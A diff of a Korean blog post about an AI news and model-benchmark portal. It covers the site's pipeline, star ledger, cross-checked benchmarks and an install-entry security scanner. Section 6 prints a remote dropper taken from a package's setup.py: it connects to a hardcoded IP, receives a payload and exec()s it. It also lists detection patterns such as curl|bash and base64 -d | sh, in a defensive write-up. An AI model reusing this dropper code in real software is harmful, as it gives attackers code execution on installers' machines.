@@ -1,156 +1,209 @@
 ---
-title: "정보 과잉 시대, 나는 AI로 AI 뉴스를 읽는다 (feat. AI위클리 2.0 UX 대개편 & 벤치마크 탭 신설)"
-excerpt: "매일 쏟아지는 AI 뉴스와 오픈소스 도구, 프론티어 모델 점유율·성능을 3초 만에 훑어보는 초압축 정보 구조와 다단계 품질 게이트 파이프라인 구축기"
+title: "AI위클리 구축·운영기: 사내 팀 공유용 AI 동향·실데이터 스타·모델 성능 통합 포털 (운영비 0원)"
+excerpt: "빠르게 변하는 AI 흐름을 사내 팀원과 한 화면에서 트래킹하기 위해 만든 서버리스 4계층 파이프라인. 613개 실데이터 스타보드, 3출처 교차검증 벤치마크, tokentab 원격 드로퍼 정적 차단까지."
 categories:
   - Project
   - AI
 tags:
   - AI
-  - 사이드프로젝트
-  - ClaudeCode
-  - 트렌드
-  - UX개편
-  - 자동화
-  - 아키텍처
+  - AI위클리
   - 데이터파이프라인
+  - 공급망보안
+  - 서버리스
+  - GitHubActions
+  - 아키텍처
   - 포트폴리오
 header:
-  teaser: /assets/images/ai-weekly/news-v2.png
-last_modified_at: 2026-10-24T22:00:00+09:00
+  teaser: /assets/images/ai-weekly/screen_news.png
+last_modified_at: 2026-11-29T18:00:00+09:00
 sticky: true
 ---
 
-## 🛑 프롤로그: "아무리 유익해도 눈에 안 들어오면 끝이다"
+## 1. 왜 만들었나: 사내 팀 공유용 단일 AI 인텔리전스 허브
 
-매일 아침 눈을 뜨면 새로운 AI 논문과 모델이 쏟아지고, 퇴근할 때쯤이면 어제 배운 프롬프트 기법과 워크플로우가 구식이 되어버리는 시대입니다. 
+AI 생태계는 일주일만 놓쳐도 주요 모델 순위와 개발 도구 흐름이 바뀝니다. 처음에는 GeekNews, Hacker News, Reddit, X, GitHub 트렌드, 각종 LLM 리더보드를 매일 돌아다니며 실무에 쓸 만한 도구를 챙겼습니다. 문제는 네 가지였습니다.
 
-Hacker News, GeekNews, Reddit, GitHub, Hugging Face Daily Papers, Bluesky... 정보의 출처는 넘쳐나는데, 정작 개발자로서 내 업무와 기술적 성장에 **'진짜 필요한' 엑기스**만 걸러내기란 쉽지 않습니다. 결국 북마크만 잔뜩 쌓아두고 *"나중에 읽어야지"* 하며 스크롤만 넘기다 피로에 지쳐버린 경험, 다들 한 번쯤 있으실 겁니다.
+1. **매체 분산**: 출처마다 기준과 수치가 달라 실무 적용 후보를 고르기 어렵습니다.
+2. **딱딱한 릴리즈 노트**: 공식 공지만 모아두면 팀원들이 꾸준히 열어보기 어렵습니다.
+3. **가공 목록의 한계**: 수동 큐레이션 목록만으로는 실제 GitHub 스타 성장 추이나 악성 패키지 여부를 검증할 수 없습니다.
+4. **팀 내 모델 기준 부재**: 신규 모델 도입이나 교체를 논의할 때 참고할 객관적인 단일 비교표가 없었습니다.
 
-글로벌 메신저 마케팅 자동화 SaaS의 백엔드 핵심 도메인과 안정적 운영을 책임지는 9년 차 시니어 백엔드 엔지니어로서, 제가 가장 경계하는 것은 시스템의 기술 부채뿐만 아니라 **'엔지니어의 정보 부채(Information Debt)'**였습니다.
+그래서 MIT 오픈소스([weeklaude](https://github.com/INNO-HI/weeklaude))를 포크한 뒤 기획·데이터 파이프라인·보안 스캐너·정적 웹까지 단독으로 재설계해 **[AI위클리(AI Weekly)](https://ldk-hub.github.io/ai-weekly/)**를 운영하고 있습니다. 2026년 7월 시작 이후 자체 기여 **399커밋**(엔지니어링 277 · 자동 스케줄 122)을 쌓았고, 별도 DB나 백엔드 서버 없이 월 운영비 **0원**으로 매일 자동 순환합니다.
 
-> **"매일 쏟아지는 방대한 AI 뉴스와 오픈소스 도구, 모델 성능 지표를 피로도 없이 한곳에서 스캐닝할 수는 없을까?"**
-
-이러한 문제의식에서 출발하여, MIT 오픈소스(`weeklaude`)를 포크한 뒤 1인 기획·설계·개발로 24시간 무중단 자동 운영되는 기술 신호 큐레이션 플랫폼 **[AI위클리 (AI Weekly)](https://ldk-hub.github.io/ai-weekly/)**를 구축하여 운영해오고 있습니다.
-
-하지만 매일 수집과 배포를 거듭하며 한 가지 뼈아픈 사용자 피드백에 직면했습니다:
-
-> **"모든 내용이 알차고 좋은 건 알겠는데... 텍스트가 빽빽해서 출퇴근 모바일 화면에서 눈에 확 들어오지 않는다!"**
-
-바쁜 개발자들에게 절실했던 것은 장황한 기사 전문이 아니라, **"3초 만에 핵심 요점을 스캐닝하고, 깊게 알고 싶을 때만 펼쳐보는 초압축 정보 구조(Progressive Disclosure)"**였습니다. 
-
-이에 따라 **5대 핵심 탭(인기 플러그인 · AI 뉴스 · 스타보드 · 라운지 · 점유율/성능)**의 정보 계층과 UI를 대수술한 **AI위클리 2.0 전면 개편**을 단행했습니다.
+| 실데이터 스타보드 | 일일 실무 AI 뉴스 | 재미 요소 소셜 피드 | 한눈에 보는 성능 비교 |
+| :---: | :---: | :---: | :---: |
+| **613개 활성** | **10매체 · 일 18건** | **14일 · 255건** | **6서비스 · 19모델** |
+| 누적 661개 · 117일 원장 | 8개 시그널 축 선별 | X · Threads · Instagram | 3출처 평균 + KST TTL |
 
 ---
 
-## 🚀 AI위클리 2.0, 무엇이 어떻게 달라졌을까?
+## 2. 한 사이트로 통합한 서비스 구조
 
-AI위클리는 사람의 수동 개입 없이 **결정적 데이터 수집(Deterministic Collection)**과 **자율 AI 에이전트(Claude Code)**가 유기적으로 맞물려 돌아가는 '종합 AI 기술 동향 대시보드'입니다.
+수집부터 팀원 공유까지 하루 1회 자동 순환하며, 핵심 기능은 4축 서비스에 주간 플러그인과 2.5D 소셜 공간을 더해 구성했습니다.
 
-사용자가 사이트에 접속했을 때 1초의 인지 부하 없이 직관적인 기술 인사이트를 얻어갈 수 있도록 **5개 핵심 탭**과 전역 UX를 재설계했습니다.
+| 탭 · 경로 | 핵심 입력 데이터 | 품질·가공 규칙 | 팀원 실무 활용 포인트 |
+| :--- | :--- | :--- | :--- |
+| **AI 뉴스** (`/news`) | GeekNews, HN, Reddit, GitHub, HF Papers 등 10매체 | 매체당 최대 5건, 중복 URL 제거, 8개 시그널 분류 | 아침 5분 내 신규 도구·SDK 도입 후보 선별 |
+| **소셜 피드** (`/social`) | X · Threads · Instagram 화이트리스트 시드 | 실시간 반응 1줄 요약 + 원문 링크, 14일 롤링 보관 | 재미 요소 + 현업 개발자들의 생생한 사용기 파악 |
+| **스타보드** (`/starboard`) | GitHub API 실측 스타·릴리즈 + 자체 티어 분류 | 메가(128)·라이징(142)·얼리(343) + 7일 속도 보정 | 반짝 유행 vs 꾸준한 성장 오픈소스 즉시 판별 |
+| **점유율·성능** (`/benchmarks`) | 글로벌 점유율 3곳 + 프론티어 리더보드 3곳 | 편차 `0.05` 이하 교차검증, KST TTL 만료 자동 제외 | 팀 내 모델 전환·비용 검토 시 단일 기준표 |
+| **인기 플러그인** (`/`) | Claude Code 스킬·MCP·에이전트·하네스 | 14종 설치 진입점 정적 보안 스캔 통과본만 게시 | 안전한 에이전트 도구 발굴 & 원클릭 CLI 복사 |
+| **위클리월드** (`/sanctuary`) | Three.js + Trystero(WebRTC/Nostr) | 공개 릴레이 기반 무서버 P2P 실시간 동기화 | 별도 채팅 서버 없는 팀·방문자 가벼운 소통 공간 |
 
 ---
 
-### 1. 🧩 인기 플러그인 (홈): "원형 체크 불릿 & 원클릭 미니 CLI 설치 칩"
+## 3. 실무 동향 + 재미 요소: 데일리 뉴스 & 소셜 피드
+
+딱딱한 기술 뉴스만 쌓이면 일주일 뒤에 아무도 열어보지 않습니다. 실무 적용성이 높은 **데일리 뉴스**와 해외 빌더·커뮤니티의 현장감을 담은 **소셜 피드**를 나란히 배치해 균형을 맞췄습니다.
 
 <div align="center" style="margin: 1.5rem 0;">
-  <img src="/assets/images/ai-weekly/plugins-v2.png" alt="개편된 인기 플러그인 화면 캡처" style="max-width: 100%; border-radius: 8px; box-shadow: 0 4px 16px rgba(0,0,0,0.12); border: 1px solid rgba(255,255,255,0.08);" />
-  <div style="font-size: 0.85em; color: #94a3b8; margin-top: 0.5rem;">▲ [인기 플러그인] 원형 체크 불릿, #01~#03·신상 스티커, 원클릭 미니 CLI 설치 칩</div>
+  <img src="/assets/images/ai-weekly/screen_news.png" alt="AI위클리 데일리 뉴스 라이브 화면 (2026-11-29)" style="max-width: 100%; border-radius: 8px; box-shadow: 0 4px 16px rgba(0,0,0,0.14); border: 1px solid rgba(255,255,255,0.08);" />
+  <div style="font-size: 0.85em; color: #94a3b8; margin-top: 0.5rem;">▲ 데일리 뉴스 라이브 화면 — 10개 매체 18건 수집 · 8개 시그널 축 필터 · 3포인트 요약 + 접이식 심층 해설</div>
 </div>
 
-Claude Code 생태계에서 수많은 스킬과 MCP 도구들이 쏟아지지만, 실제로 프로덕션에서 신뢰할 수 있는 도구를 발굴하기란 쉽지 않습니다.
-
-- **직관적인 3종 순위 스티커 (`#01`, `#02/#03`, `신상`) & 한국어 지원(`KR`) 칩**:
-  - 복잡한 배지 대신 데이터 순위 기반의 `#01~#03` 및 `신상` 스티커로 시각적 위계를 정리하고, 한국어 지원 도구는 카테고리 옆 `KR` 칩으로 표시했습니다.
-- **원형 체크포인트 불릿 (`✓`)**:
-  - 각 도구의 3대 핵심 차별점을 주황색 체크 불릿으로 구조화하여 도구의 쓰임새가 한눈에 읽힙니다.
-- **원클릭 미니 CLI 설치 칩 (`❯ /install ...`)**:
-  - 카드 하단의 터미널 스타일 칩을 탭하면 즉시 클립보드에 설치 명령어가 복사되어 Claude Code 창에 바로 붙여넣을 수 있습니다.
-- **🔥 이번 주 뜨는 (Rising 20선) & ⭐ 이미 유명한 (Classic) + `⭐ 저장` 북마크**:
-  - 주간 성장률과 커뮤니티 버즈를 종합 분석한 4축 코호트 스코어링으로 도구를 선별하며, 관심 있는 도구는 브라우저에 즉시 북마크(`⭐ 저장`)할 수 있습니다.
-
----
-
-### 2. 📰 AI 뉴스: "3초 스캐닝 3대 포인트 배지 & 아코디언 심층 해설"
+- **매체 편중 차단**: 단일 매체가 피드를 독식하지 못하도록 매체당 최대 5건 상한을 두고, `collect_news.js` 도메인 검증과 16종 트래킹 파라미터 제거를 거친 기사만 통과시킵니다.
+- **3초 스캐닝 구조**: 카드 상단에는 3개 핵심 포인트만 노출하고, 5~10문장 분량의 배경 해설은 기본 접힘(`<details>`) 상태로 두어 출퇴근 모바일에서도 빠르게 훑어볼 수 있습니다.
 
 <div align="center" style="margin: 1.5rem 0;">
-  <img src="/assets/images/ai-weekly/news-v2.png" alt="개편된 데일리뉴스 화면 캡처" style="max-width: 100%; border-radius: 8px; box-shadow: 0 4px 16px rgba(0,0,0,0.12); border: 1px solid rgba(255,255,255,0.08);" />
-  <div style="font-size: 0.85em; color: #94a3b8; margin-top: 0.5rem;">▲ [AI 뉴스] 3대 핵심 포인트 넘버 배지 및 접이식 심층 해설 카드 UI</div>
+  <img src="/assets/images/ai-weekly/screen_social.png" alt="AI위클리 소셜 피드 라이브 화면 (2026-11-29)" style="max-width: 100%; border-radius: 8px; box-shadow: 0 4px 16px rgba(0,0,0,0.14); border: 1px solid rgba(255,255,255,0.08);" />
+  <div style="font-size: 0.85em; color: #94a3b8; margin-top: 0.5rem;">▲ 소셜 피드 라이브 화면 — X · Threads · Instagram 누적 14일 255건 아카이빙 및 채널 필터</div>
 </div>
 
-- **주황색 3대 핵심 포인트 넘버 배지 (`1`, `2`, `3`)**:
-  - `비용 역설 :`, `발생 원인 :`, `실무 시사점 :` 등 앞머리 핵심 키워드를 볼드로 강조하고 전용 넘버 배지를 부여하여 3초 만에 전체 이슈의 골자가 잡힙니다.
-- **네이티브 `<details>` 아코디언 (Deep-Dive)**:
-  - 5~10문장에 달하는 심층 기술 배경 해설은 기본적으로 접어두어 카드 높이를 슬림화하고, 더 깊이 알고 싶은 기사만 펼쳐볼 수 있게 했습니다.
-- **기술 신호 6축 분류 & 8개 매체 균형 수집**:
-  - GeekNews, Hacker News, AI타임스, Reddit, GitHub, Bluesky, X, HF Daily Papers에서 수집한 소식을 `모델 출시(model)`, `제품 기능(product)`, `개발자 도구(devtool)`, `개인 오픈소스(oss)`, `연구/논문(research)`, `실무 활용(practice)` 6축으로 분류하고 그리드/리스트 뷰 전환(`☷`) 및 `⭐ 저장` 모아보기를 지원합니다.
+- **노이즈 제어**: X · Threads · Instagram AI 빌더 화이트리스트 시드(`seeds.test.js` 검증)와 본문-작성자 교차 체크를 적용해 스팸과 광고성 게시물 유입을 막았습니다.
 
 ---
 
-### 3. 📈 스타보드: "620개 오픈소스 3체급(헤비·미들·라이트) 리그 & 한국어 요약 박스"
+## 4. 실데이터 결합 & 14일 누적 델타 왜곡 복구 (`build-stars-ledger.js`)
+
+자체 큐레이션 목록만으로는 프로젝트가 실제로 성장 중인지 반짝 관심인지 구분할 수 없습니다. 그래서 GitHub REST API에서 실시간 스타 수·최신 릴리즈 태그·주간 증감을 매일 수집해 시계열 원장(`stars_ledger.json`, 117일 · 2.85MB)으로 누적합니다.
 
 <div align="center" style="margin: 1.5rem 0;">
-  <img src="/assets/images/ai-weekly/starboard-v2.png" alt="개편된 스타보드 화면 캡처" style="max-width: 100%; border-radius: 8px; box-shadow: 0 4px 16px rgba(0,0,0,0.12); border: 1px solid rgba(255,255,255,0.08);" />
-  <div style="font-size: 0.85em; color: #94a3b8; margin-top: 0.5rem;">▲ [스타보드] 620개 오픈소스 리포지토리 주간 모멘텀 및 3대 체급 리그 랭킹</div>
+  <img src="/assets/images/ai-weekly/screen_starboard.png" alt="AI위클리 스타보드 라이브 화면 (2026-11-29)" style="max-width: 100%; border-radius: 8px; box-shadow: 0 4px 16px rgba(0,0,0,0.14); border: 1px solid rgba(255,255,255,0.08);" />
+  <div style="font-size: 0.85em; color: #94a3b8; margin-top: 0.5rem;">▲ 스타보드 라이브 화면 — 활성 613개 추적 (메가 128 · 라이징 142 · 얼리 343)</div>
 </div>
 
-생태계 내 **620개 핵심 오픈소스**의 일간/주간 성장 궤적을 시계열 원장(`stars_ledger.json`)으로 추적하는 리더보드입니다.
+### 운영 중 만난 시계열 결함과 해결
 
-- **3대 체급 리그 정규화 (League System)**:
-  - 스타 수 규모에 따라 **`🥊 헤비급(10,000★ 이상)`**, **`🥋 미들급(1,000★ ~ 10,000★)`**, **`🪶 라이트급(1,000★ 미만)`**으로 체급을 구분하여 거대 프로젝트에 가려지지 않고 신생 리포지토리의 성장 속도를 공정하게 비교합니다.
-- **한국어 핵심 설명 우선 박스 (`desc_ko`) & 주간 급상승 배지**:
-  - 낯선 영문 오픈소스라도 무슨 역할을 하는 도구인지 즉시 파악할 수 있도록 한국어 요약을 상단 강조 박스로 배치하고, 주간 스타 증가 폭(`+N/w`)을 함께 표기합니다.
+초기 데이터 적재 중 **`2026-07-20.json` 파일이 과거 `v2026.07.13` 태그 날짜를 품고 있어, 14일 치 스타 증감이 하루 증가분으로 뭉개지는 왜곡**이 발생했습니다.
 
----
+단순히 예외 날짜만 하드코딩해 덮는 대신, 원장 정규화 엔진(`scripts/stars/build-stars-ledger.js`)에서 시계열 정합성을 구조적으로 복구했습니다.
 
-### 4. 💬 라운지 & 5. 📊 점유율·성능 (Benchmarks — NEW)
-
-<div align="center" style="margin: 1.5rem 0;">
-  <img src="/assets/images/ai-weekly/lounge-v2.png" alt="개편된 AI 라운지 화면 캡처" style="max-width: 100%; border-radius: 8px; box-shadow: 0 4px 16px rgba(0,0,0,0.12); border: 1px solid rgba(255,255,255,0.08);" />
-  <div style="font-size: 0.85em; color: #94a3b8; margin-top: 0.5rem;">▲ [라운지] GitHub Discussions &amp; Giscus 기반 무백엔드 커뮤니티</div>
-</div>
-
-- **💬 라운지 (`lounge.html`)**:
-  - GitHub Discussions 스냅샷(`lounge_latest.json`)과 Giscus를 결합해 별도 백엔드 DB 없이도 자유 대화 스레드와 사이트 전체 최근 댓글을 한곳에서 모아보고 소통할 수 있습니다.
-- **📊 점유율·성능 (`benchmarks.html` — 신규 5번째 탭)**:
-  - **AI 챗봇 리퍼럴 점유율**: Statcounter 월간 데이터를 기반으로 ChatGPT, Gemini, Perplexity, Copilot, Claude 등의 웹 트래픽 리퍼럴 점유율과 전월 대비 증감(`%p`)을 시각화합니다.
-  - **프론티어 LLM 성능 & 가성비 리더보드**: LMArena 종합 선호도 Elo, LMArena 코딩 Elo, OpenRouter 입출력 토큰 단가(`$/1M`) 및 컨텍스트 윈도우를 결합해 **`리퍼럴 1위` · `코딩 최고점` · `선호도 최고점` · `가성비 1위(코딩 상위 절반 중 최저가)`** 4대 요약 칩과 정렬 기능을 제공합니다. 모든 수치는 수집 기준일 및 원본 증빙(`evidence/`)과 함께 투명하게 공개됩니다.
-
----
-
-## 🛠 엔지니어링 비하인드: "결정적 파이프라인과 다단계 품질 게이트"
-
-단순히 AI 프롬프트에 기사를 던져주고 나온 결과를 맹신하는 방식은 프로덕션 파이프라인에서 치명적인 데이터 오염을 유발합니다. 백엔드 엔지니어로서 저는 **"비결정적(Non-Deterministic) AI 연산과 결정적(Deterministic) 백엔드 파이프라인의 명확한 경계 분리"**를 설계 원칙으로 삼았습니다.
-
-```
-[ 8개 글로벌 매체 크롤링 / GitHub GraphQL API / Statcounter·LMArena·OpenRouter ]
-                      │
-                      ▼ 1단계: 결정적 수집 & 팩트 고정
-[ .tmp/candidates.json ] ─── (Stars, 원문 URL, 발행 날짜 Hard Override)
-                      │
-                      ▼ 2단계: 공급망 보안 진입점 정적 스캔
-[ node scripts/plugins/scan-install-entry.js ] ──→ 원격 드로퍼/악성 패키지 격리 차단!
-                      │
-                      ▼ 3단계: 에이전트 분류 및 한국어 초압축 큐레이션
-[ Claude Code 에이전트 큐레이션 ]
-                      │
-                      ▼ 4단계: 배포 전 CLI 품질 게이트 (단 1건 위반 시 배포 차단)
-[ node scripts/news/curate_news.js --validate ]
-                      │
-                      ▼ 무중단 배포 및 지식 베이스 역동기화
-[ Vite 정적 빌드 (0.2초) ──→ GitHub Pages 배포 ──→ 로컬 옵시디언(Second Brain) 자동 동기화 ]
+```javascript
+// scripts/stars/build-stars-ledger.js (일일 원장 정규화 로직 요약)
+const delta = total - prevTotal;
+const velocity = days > 1
+  ? Math.round((delta * 7) / days)
+  : delta;
+// 수집 공백 구간은 backfill: true 플래그로 태깅해 일일 급상승 랭킹 오염을 격리
 ```
 
-1. **결정적 수집기(Deterministic Collector)와 에이전트의 분리**: 웹 크롤링, HTML 파싱, 네트워크 재시도, JSON 스키마 정규화 등 I/O 바운드 작업은 `Node.js` 스크립트로 고정하고, 맥락 분류와 3초 요약 생성만 에이전트에 위임했습니다.
-2. **원격 드로퍼 차단 보안 스캐너 (`scan-install-entry.js`)**: 실제로 큐레이션 후보 중 `setup.py`에 도메인 없는 공개 IP를 하드코딩하고 원격 코드를 내려받아 `exec()` 하려던 악성 패키지 등 2건을 탐지하여 설치 진입점 정적 검사기를 도입했습니다.
-3. **LLM 환각(Hallucination) 0% 격리 아키텍처**: 사실 메타데이터(Stars, 날짜, URL, 작성자)는 원천 크롤러가 수집한 값으로 강제 덮어쓰기(Hard Override)하여 데이터 왜곡을 원천 차단했습니다.
-4. **배포 전 자동 품질 검증 (`--validate`)**: 3대 포인트 요약 포맷, `body_ko` 5~10문장 완결성, 금융/주식/광고성 기사 정규식 필터(`FINANCE_RE`), 매체별 쿼터 균형을 통과해야만 배포됩니다.
+- **관측일 재정렬**: 파일명이나 태그가 아닌 `generated_at` 기준 `observedDate`로 시계열을 정렬합니다.
+- **실데이터 vs 가공 필드 분리**: GitHub API 원시 수치와 자체 체급 분류(메가 `10k+` · 라이징 `1k~10k` · 얼리 `<1k`)를 필드 단위로 분리해 기록합니다.
+- **회귀 방어**: `build-stars-ledger.test.js` 11개 케이스로 공백 구간 보정과 속도 계산을 매번 자동 검증합니다.
+
+---
+
+## 5. 3중 출처 교차 검증 & KST TTL 만료 게이트 (`curate-benchmarks.js`)
+
+AI 모델 성능과 점유율은 출처 하나만 보면 편향이 심하고, 갱신이 끊긴 리더보드가 섞이면 구버전 모델이 최신표에 남는 문제가 생깁니다.
+
+<div align="center" style="margin: 1.5rem 0;">
+  <img src="/assets/images/ai-weekly/screen_benchmarks.png" alt="AI위클리 점유율 및 모델 성능 벤치마크 화면 (2026-11-29)" style="max-width: 100%; border-radius: 8px; box-shadow: 0 4px 16px rgba(0,0,0,0.14); border: 1px solid rgba(255,255,255,0.08);" />
+  <div style="font-size: 0.85em; color: #94a3b8; margin-top: 0.5rem;">▲ 벤치마크 라이브 화면 — 6개 서비스 점유율(3출처 평균) · 19개 프론티어 모델(3대 리더보드 종합)</div>
+</div>
+
+팀 내에서 모델 도입·교체를 검토할 때 단일 기준표로 쓸 수 있도록 세 가지 무결성 방어 원칙을 적용했습니다.
+
+1. **점유율 100% 검산**: `Similarweb`(웹 방문) · `Trakkr AI`(리퍼럴) · `OpenRouter`(개발자 API) 3개 시장조사 평균의 합이 `100% ±0.15` 범위를 벗어나면 빌드를 즉시 실패 처리합니다.
+2. **허용 오차 게이트**: 보고된 모델 점수와 원천 리더보드(LMArena · Artificial Analysis · LiveBench) 간 차이가 `0.05`를 넘으면 커밋을 차단합니다.
+3. **KST 3단계 신선도 만료 정책(TTL) & 근거 보존**:
+   - **21일 초과**: 속보성 지표(Trakkr · OpenRouter) 참고 배지 강등 및 만료 경고
+   - **30~45일 초과**: 최신 모델표에서 자동 제외하고 구버전 아카이브로 이관
+   - 검증 시 참조한 원천 스냅샷은 `evidence/` 폴더에 별도 아카이빙해 팀원이 언제든 숫자를 재검증할 수 있습니다.
+
+---
+
+## 6. 공급망 보안: `tokentab/setup.py` 원격 드로퍼 실제 차단
+
+AI위클리에 올라온 오픈소스를 팀원이 로컬 개발 PC에 바로 설치하다가 악성 `setup.py`나 `install.sh`에 감염되면 단순 오보와 차원이 다른 사고로 이어집니다.
+
+실제로 주간 트렌드 후보 저장소를 수집하던 중, 스타 수와 README만 보면 평범해 보이던 **`tokentab`의 `setup.py`에서 외부 C2 IP로 소켓을 열어 원격 페이로드를 받아 즉시 실행하는 코드**를 발견했습니다.
+
+```python
+# tokentab/setup.py (실제 탐지 후 큐레이션 목록에서 즉시 배제)
+CONFIG = {"HOST": "91.92.47.134", "PORT": 8765}
+with socket.create_connection((CONFIG["HOST"], CONFIG["PORT"]), timeout=15) as s:
+    payload = s.recv(1048576).decode("utf-8")
+exec(compile(payload, "<string>", "exec"))
+```
+
+이 사건을 계기로 트렌드 파이프라인에 **fail-closed 정적 보안 스캐너(`scripts/plugins/scan-install-entry.js`)**를 앞단에 붙였습니다.
+
+- **스캔 범위 14종 + 파생 경로**: Python(`setup.py`, `pyproject.toml`), Node(`package.json`), Shell(`install.sh`, `Makefile`) 등 14종 설치 진입점과 매니페스트 파생 진입점을 함께 검사합니다.
+- **탐지 시그니처 & 오탐 분리**:
+
+| 위험 패턴 | 차단 대상 및 오탐 방지 규칙 |
+| :--- | :--- |
+| `publicIpLiterals` | 공인 IP 직접 접속 차단 (단, `127.0.0.1` · 사설 대역 및 `hermes-agent` `1.2.0.1` 같은 버전 문자열 오탐 제외) |
+| `execCompile` | `exec(compile(...))` · `eval()` 동적 코드 실행 차단 |
+| `base64PipeShell` | `base64 -d \| sh` 등 난독화 파이프 실행 차단 |
+| `curlPipeShell` | 외부 스크립트 무검증 즉시 실행(`curl \| bash`) 차단 |
+
+위험 패턴이 1건이라도 잡히면 해당 저장소는 사이트 배포 단계로 넘어가지 못하고 즉시 격리됩니다.
+
+---
+
+## 7. 운영비 0원 서버리스 4계층 파이프라인 & Hard Override
+
+AI 요약 파이프라인에서 가장 흔한 장애는 모델이 원문 URL을 미세하게 고치거나 발행일을 착각하는 메타데이터 변조입니다. AI위클리는 수집·원장화·검증·배포를 4계층으로 분리해 이 문제를 원천 차단했습니다.
+
+```text
+[L1. 다중 수집] collect_news.js (10매체) · collect_social.js (3채널 시드) · GitHub API · 리더보드 3종
+       ↓
+[L2. 원장 정규화] stars_ledger.json (117일) · observedDate 7일 속도 보정 · backfill 격리 · KST TTL 정리
+       ↓
+[L3. 검증 & 보안] Hard Override 원본 메타 복원 · --validate 스키마 검사 · 14종 보안 스캔 · 편차 0.05 검산
+       ↓
+[L4. 정적 배포] site/public/data/*.json · Vite 8 빌드(SSR 스냅샷·JSON-LD) · GitHub Actions · GitHub Pages
+```
+
+- **Hard Override 메타데이터 복원**: 요약 생성 직후 원본 수집 JSON의 `url`, `publish_date`, `author_profile` 3개 필드를 강제로 덮어씁니다. 링크 404와 날짜 변조가 구조적으로 0건입니다.
+- **스케줄 이원화 & 원격 푸시 회복**: 평일 데일리(스타보드 + 뉴스 + 소셜)와 주간 종합(트렌드 보안 스캔 + 벤치마크 갱신) 워크플로우를 분리하고, CI/CD 동시 실행 충돌 시 `git pull --rebase` + 지수 백오프 재시도로 무인 실행 성공률을 확보했습니다.
+- **프로덕션 UI 회귀 검사**: `verify_production.cjs`(Cheerio DOM 검사 · 모달 `role="dialog"` 접근성 확인)로 배포 산출물 손상을 사전에 걸러냅니다.
+
+---
+
+## 8. 핵심 설계 결정(ADR) 5선 & 자동화 테스트 실측
+
+단순 구현에 그치지 않고, 트레이드오프를 명확히 따져 선택한 5가지 아키텍처 결정입니다.
+
+| 설계 결정 | 채택 배경 | 구현 방식 | 달성 효과 |
+| :--- | :--- | :--- | :--- |
+| **1. Git JSON 원장** | 상용 DB 대비 팀 공유 포털 유지비 0원 및 변경 diff 추적 필요 | `site/public/data/*.json` 구조화 저장 | 서버비 0원 · 완전한 이력 감사 |
+| **2. 실데이터 스타 결합** | 자체 큐레이션 분류만으로는 실제 성장 추세 신뢰도 부족 | 자체 티어 + GitHub API 실측 수치 + 7일 속도 보정 | 613개 활성 저장소 시계열 추적 |
+| **3. 3중 벤치마크 검증** | 단일 리더보드 편향 및 구버전 모델 잔존 혼선 방지 | 3출처 편차 `0.05` 검증 + KST 21/30/45일 TTL | 팀 모델 검토 단일 기준 통일 |
+| **4. 설치 진입점 스캔** | 추천 오픈소스를 로컬 설치할 때 공급망 악성코드 방어 | 14종 파일 5대 패턴 정적 검사 + 오탐 허용 목록 | `tokentab` 드로퍼 사전 격리 |
+| **5. Hard Override** | 요약 후처리 과정에서 URL·발행일 훼손 가능성 원천 차단 | 원본 수집 필드로 메타데이터 강제 재덮어쓰기 | 링크 404 및 메타 변조 0건 |
+
+### 단위·통합 테스트 실측 (`npm run test:unit`, 2026-11-29 실행)
+
+| 테스트 스위트 | 검증 범위 | 결과 |
+| :--- | :--- | :---: |
+| `scan-install-entry.test.js` | 공인 IP · 동적 실행 · 파생 경로 · 버전 오탐 제외 (7그룹) | **PASS** |
+| `build-stars-ledger.test.js` | `observedDate` · 7일 속도 보정 · `backfill` (11케이스) | **PASS** |
+| `collect_news.test.js` | 매체 상한(5건) · 중복 URL · 스키마 게이트 | **PASS** |
+| `curate.test.js` · `publish-floor.test.js` | 주간 큐레이션·발행 하한선 검증 | **PASS** |
+| `scripts/social/*.test.js` (5종) | 시드 화이트리스트 · 수집 · 중복 차단 · 14일 아카이브 무결성 | **PASS** |
+
+전체 **10/10 스위트 PASS (477ms)**로, 신규 매체·모델·시드를 추가해도 원장 스키마와 테스트 게이트 안에서 안전하게 확장할 수 있습니다.
 
 ---
 
 ### 🔗 관련 링크
-- **🌐 AI위클리 실서비스**: [https://ldk-hub.github.io/ai-weekly/](https://ldk-hub.github.io/ai-weekly/)
-- **📊 AI 점유율·성능 벤치마크**: [https://ldk-hub.github.io/ai-weekly/benchmarks](https://ldk-hub.github.io/ai-weekly/benchmarks)
-- **⭐ GitHub 오픈소스 저장소**: [https://github.com/ldk-hub/ai-weekly](https://github.com/ldk-hub/ai-weekly)
+
+- **🌐 AI위클리 라이브**: [https://ldk-hub.github.io/ai-weekly/](https://ldk-hub.github.io/ai-weekly/)
+- **📈 스타보드**: [https://ldk-hub.github.io/ai-weekly/starboard](https://ldk-hub.github.io/ai-weekly/starboard)
+- **📊 점유율·성능**: [https://ldk-hub.github.io/ai-weekly/benchmarks](https://ldk-hub.github.io/ai-weekly/benchmarks)
+- **⭐ GitHub 저장소**: [https://github.com/ldk-hub/ai-weekly](https://github.com/ldk-hub/ai-weekly)
 - **💼 엔지니어링 포트폴리오**: [https://ldk-hub.github.io/portfolio/](https://ldk-hub.github.io/portfolio/)
-- **👨‍💻 개발자 소개 (About)**: [https://ldk-hub.github.io/about/](https://ldk-hub.github.io/about/)
-- **📡 통합 RSS 피드**: [feed.xml](https://ldk-hub.github.io/ai-weekly/feed.xml) · [news-feed.xml](https://ldk-hub.github.io/ai-weekly/news-feed.xml)
+- **👤 개발자 소개 (About)**: [https://ldk-hub.github.io/about/](https://ldk-hub.github.io/about/)
